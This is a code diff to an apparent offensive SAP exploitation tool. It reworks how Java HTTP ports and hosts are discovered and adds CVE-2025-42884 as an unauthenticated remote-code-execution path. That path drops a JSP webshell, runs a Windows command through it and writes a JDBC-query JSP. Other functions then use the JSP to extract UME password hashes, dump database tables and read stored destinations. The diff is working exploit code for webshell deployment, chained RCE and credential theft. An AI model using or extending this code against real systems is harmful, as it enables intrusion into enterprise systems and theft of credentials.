@@ -136,63 +136,98 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
         print(f"[!] {node.sid}: cached JDBC JSP no longer responds — discarding")
         node.java_db_jsps.remove(cached)
 
-    # Resolve Java HTTP port.
-    http_port = getattr(node, "cve_2025_31324_port", 0) or 0
+    # Issue #255 — resolve host AND port from the owning instance
+    # (previously host was node.ip, paired with an instance-derived
+    # port — wrong box on a multi-host node).  host_for_jsp is also
+    # what the JSP URL below is built against, so the deploy writes
+    # to the box the URL will later fetch from.
+    #
+    # Adversarial review of the first #255 cut caught: delegating the
+    # whole resolution to _find_java_http_endpoint made its convention
+    # step (5NN00 unconditionally) fire ahead of the authoritative
+    # /useradmin/ sweep below — so a node with scanned instances but
+    # no Java HTTP actually listening would get http_port=50000 by
+    # convention and the sweep's "does this port answer?" probe
+    # never ran.  Restore the pre-#255 ordering inline: CVE scalar,
+    # labelled java_http, THEN the sweep, THEN the helper (which is
+    # now label+convention only).
+    from sapmap_exploit import (_find_java_http_endpoint, _inst_host,
+                                 _host_for_port)
+    http_port = int(getattr(node, "cve_2025_31324_port", 0) or 0)
+    host_for_jsp = _host_for_port(node, http_port) if http_port else ""
     if not http_port:
         for inst in node.instances:
-            for p, svc in inst.ports.items():
+            for p, svc in (inst.ports or {}).items():
                 if svc == "java_http":
-                    http_port = p; break
-            if http_port: break
+                    http_port = p
+                    host_for_jsp = _inst_host(inst, node)
+                    break
+            if http_port:
+                break
     if not http_port:
         # Self-discovery: probe /useradmin/ across the common Java
-        # HTTP ports (50N00).  A HTTP response — any status — proves
-        # the port hosts an AS Java, so we can target it for deploy.
-        # This covers the case where the port came from a lateral-
-        # pivot destination (e.g. S4H_TO_SJJ at :50200) and no
-        # standalone fingerprint pass ever ran against the node.
-        _host = node.ip or node.hostname
-        if _host:
-            print(f"[*] {node.sid}: no Java HTTP port on node — sweeping "
-                  f"50N00 candidates via /useradmin/ probe")
-            try:
-                import sapmap_rfc as _rfc_pre
-                _seen = set()
-                _cands = []
-                for _inst in getattr(node, "instances", []) or []:
-                    try:
-                        _nn = int(_inst.instance_nr)
-                        _p = 50000 + _nn * 100
-                        if _p not in _seen:
-                            _seen.add(_p); _cands.append(_p)
-                    except (ValueError, AttributeError, TypeError):
-                        pass
+        # HTTP ports (50N00) — but at each INSTANCE's own host, not
+        # a single node-level fallback (issue #255).  Covers the case
+        # where the port came from a lateral-pivot destination (e.g.
+        # S4H_TO_SJJ at :50200) and no fingerprint pass ran against
+        # the node.
+        try:
+            import sapmap_rfc as _rfc_pre
+            _seen = set()
+            _cands = []  # (host, port) pairs
+            for _inst in getattr(node, "instances", []) or []:
+                _inst_h = _inst_host(_inst, node)
+                if not _inst_h:
+                    continue
+                try:
+                    _nn = int(_inst.instance_nr)
+                    _p = 50000 + _nn * 100
+                    key = (_inst_h, _p)
+                    if key not in _seen:
+                        _seen.add(key); _cands.append(key)
+                except (ValueError, AttributeError, TypeError):
+                    pass
+            # Fallback blind sweep uses node-level host (no owning
+            # instance to attribute these to).
+            _node_h = node.ip or node.hostname
+            if _node_h:
                 for _fb in (50000, 50100, 50200, 50300):
-                    if _fb not in _seen:
-                        _seen.add(_fb); _cands.append(_fb)
-                for _p in _cands:
-                    _url = f"http://{_host}:{_p}/useradmin/"
-                    _r = _rfc_pre.http_basic_auth_probe(
-                        _url, "sapmap_probe", "x", timeout=3.0)
-                    if _r.get("ok"):
-                        print(f"[+] {node.sid}: probe found live Java "
-                              f"HTTP port {_p} (HTTP {_r.get('status')})")
-                        http_port = _p
-                        # Backfill onto node so future ops skip the sweep.
-                        from sapmap_exploit import _mark_java_http_port
-                        _mark_java_http_port(node, _p)
-                        break
-            except Exception as _e:
-                print(f"[!] {node.sid}: Java HTTP port sweep errored "
-                      f"({type(_e).__name__}: {_e}) — will bail out")
+                    key = (_node_h, _fb)
+                    if key not in _seen:
+                        _seen.add(key); _cands.append(key)
+            if _cands:
+                print(f"[*] {node.sid}: no Java HTTP port on node — sweeping "
+                      f"{len(_cands)} candidate(s) via /useradmin/ probe")
+            for _h, _p in _cands:
+                _url = f"http://{_h}:{_p}/useradmin/"
+                _r = _rfc_pre.http_basic_auth_probe(
+                    _url, "sapmap_probe", "x", timeout=3.0)
+                if _r.get("ok"):
+                    print(f"[+] {node.sid}: probe found live Java "
+                          f"HTTP port {_p} on {_h} "
+                          f"(HTTP {_r.get('status')})")
+                    http_port = _p
+                    host_for_jsp = _h
+                    # Issue #255 — backfill onto the OWNING instance
+                    # (the one whose _inst_host matched _h), not the
+                    # first-instance-wins pre-#255 behaviour that
+                    # poisoned _host_for_port on multi-host nodes.
+                    from sapmap_exploit import _mark_java_http_port
+                    _mark_java_http_port(node, _p, host=_h)
+                    break
+        except Exception as _e:
+            print(f"[!] {node.sid}: Java HTTP port sweep errored "
+                  f"({type(_e).__name__}: {_e}) — will bail out")
     if not http_port:
         print(f"[-] {node.sid}: no Java HTTP port known — cannot deploy JDBC JSP")
         return ""
+    if not host_for_jsp:
+        host_for_jsp = node.ip or node.hostname
     java_inst = (http_port - 50000) // 100
 
     jsp_name = "jdb" + "".join(_r.choice(_s.ascii_lowercase) for _ in range(6)) + ".jsp"
     target_path = _java_jsp_target_path(node, java_inst, jsp_name)
-    jsp_url = f"http://{node.ip or node.hostname}:{http_port}/irj/{jsp_name}"
+    jsp_url = f"http://{host_for_jsp}:{http_port}/irj/{jsp_name}"
     _ctc_ok    = _ctc_deploy_available(node)
     _telnet_ok = (not _ctc_ok) and _telnet_deploy_available(node)
     # SAPControl OSExecute pivot — when a Type-G destination has been
@@ -202,9 +237,24 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
     # execute_os_command, which picks the SAPControl channel over GW
     # when both are present — so the same helper covers both cases.
     _sc_osexec_ok = bool(getattr(node, "_cached_sapcontrol_pivot", None))
+    # CVE-2025-42884 (EP PCM JNDI→RMI) — a Java-native unauth RCE that drops
+    # a write-capable JSP webshell.  Windows-only for now (matches
+    # drop_cve_2025_42884_shell's own OS gate), so skip it on a known-Linux
+    # node and let the admin-cred CTC/telnet paths try.  Preferred over
+    # CTC/telnet otherwise: it needs no UME admin and no specific admin
+    # endpoint, exactly the gap that strands a hardened Java-only box whose
+    # /ctc/ConfigServlet has been removed.
+    from sapmap_exploit import (execute_cve_2025_42884_via_shell,
+                                _cve_42884_available)
+    _os_lc = (node.os_type or "").lower()
+    _os_windowsish = (not _os_lc) or ("windows" in _os_lc) or ("nt" in _os_lc)
+    _cve_42884_ok = (_cve_42884_available()
+                     and bool(getattr(node, "cve_2025_42884_vulnerable", False))
+                     and _os_windowsish)
     delivery = ("CVE-2025-31324" if node.cve_2025_31324_vulnerable
                 else "GW SAPXPG"  if node.gw_vulnerable
                 else "SAPControl OSExecute" if _sc_osexec_ok
+                else "CVE-2025-42884 (JNDI→RMI webshell)" if _cve_42884_ok
                 else "CTC ConfigServlet (UME admin)" if _ctc_ok
                 else "Telnet (UME admin)" if _telnet_ok
                 else "NONE")
@@ -244,13 +294,44 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
             return ""
         print(f"[+] {node.sid}:   wrote {w.get('bytes_written', 0)} bytes "
               f"via {w.get('method', 'os_exec')}")
-    elif _ctc_ok or _telnet_ok:
-        # Post-RECON paths: try CTC first (HTTP, same port as RECON),
-        # fall through to Telnet for hardened targets that removed
-        # /ctc/ConfigServlet.
+    elif _cve_42884_ok or _ctc_ok or _telnet_ok:
+        # Java-native + post-RECON deploy paths, tried in reliability order
+        # with fall-through on failure (the multi-method-chain convention):
+        #   1. CVE-2025-42884 webshell — unauth, no admin endpoint needed.
+        #      Reuses the live JSP webshell from user-create when present,
+        #      else drops a fresh one; execute_cve_2025_42884_via_shell
+        #      re-drops via 42884 when the cached shell is stale and
+        #      drop_cve_2025_42884_shell backfills node.cve_2025_31324_port,
+        #      so write_file_via_shell works unchanged.
+        #   2. CTC ConfigServlet (UME admin) — HTTP, same port as RECON.
+        #   3. Telnet (UME admin) — for hardened targets that removed
+        #      /ctc/ConfigServlet.
         r = None
         attempted = []
-        if _ctc_ok:
+        if _cve_42884_ok:
+            attempted.append("CVE-42884")
+            from sap_cve_2025_31324 import write_file_via_shell
+            execute_cve_2025_42884_via_shell(
+                node, "cmd.exe /C echo sapmap_prime")
+            if getattr(node, "cve_2025_31324_shells", None):
+                shell_url = node.cve_2025_31324_shells[-1]["url"]
+                print(f"[*] {node.sid}:   write via     : CVE-42884 "
+                      f"webshell @ {shell_url}")
+                r = write_file_via_shell(
+                    shell_url, target_path,
+                    _jdb.JDBC_QUERY_JSP.encode("utf-8"))
+                if r.get("success"):
+                    print(f"[+] {node.sid}:   wrote "
+                          f"{r.get('chunks_written', 0)} chunk(s) of "
+                          f"base64 via CVE-42884 webshell")
+                else:
+                    print(f"[!] {node.sid}: CVE-42884 JDBC JSP write "
+                          f"failed: {r.get('error')}")
+                    r = None
+            else:
+                print(f"[!] {node.sid}: CVE-2025-42884 webshell "
+                      f"unavailable — trying post-RECON paths")
+        if (not r or not r.get("success")) and _ctc_ok:
             attempted.append("CTC")
             r = _deploy_jsp_via_ctc(node,
                                      _jdb.JDBC_QUERY_JSP.encode("utf-8"),
@@ -283,6 +364,7 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
               f"(CVE-31324 vuln={node.cve_2025_31324_vulnerable}, "
               f"GW vuln={node.gw_vulnerable}, "
               f"SAPControl OSExecute={_sc_osexec_ok}, "
+              f"CVE-42884 vuln={getattr(node, 'cve_2025_42884_vulnerable', False)}, "
               f"Java-admin-user=no)")
         return ""
 
@@ -319,7 +401,8 @@ def download_java_table(node: SAPNode, table: str, fields: str = "",
     if not jsp_url:
         return {"success": False,
                 "error": "Could not deploy JDBC JSP (need CVE-2025-31324, "
-                         "GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"}
+                         "CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, "
+                         "or UME admin cred)"}
     cols = fields.strip() if fields else "*"
     sql = f"SELECT {cols} FROM {table}"
     if where.strip():
@@ -358,7 +441,8 @@ def extract_java_password_hashes(node: SAPNode) -> dict:
     if not jsp_url:
         return {"success": False,
                 "error": "Could not deploy JDBC JSP "
-                         "(need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"}
+                         "(need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, "
+                         "SAPControl OSExecute pivot, or UME admin cred)"}
 
     print(f"[*] {node.sid}: Step 2/3 — query UME_STRINGS for j_password rows")
     print(f"[*] {node.sid}:   SQL: {_jdb.UME_HASH_QUERY}")
@@ -552,7 +636,7 @@ def assess_java_impact(node: SAPNode, state: SAPMAPState) -> dict:
     print(f"[*] {node.sid}: Step 1/3 — ensure JDBC-query JSP is deployed")
     jsp_url = _ensure_java_db_jsp(node)
     if not jsp_url:
-        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
+        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
         return result
 
     print(f"[*] {node.sid}: Step 2/3 — inventory deployed components from "
@@ -667,7 +751,7 @@ def read_java_destinations(node: SAPNode, state: SAPMAPState) -> dict:
     print(f"[*] {node.sid}: Step 1/3 — ensure JDBC-query JSP is deployed")
     jsp_url = _ensure_java_db_jsp(node)
     if not jsp_url:
-        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
+        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
         return result
 
     print(f"[*] {node.sid}: Step 2/3 — query J2EE_CONFIGENTRY for "
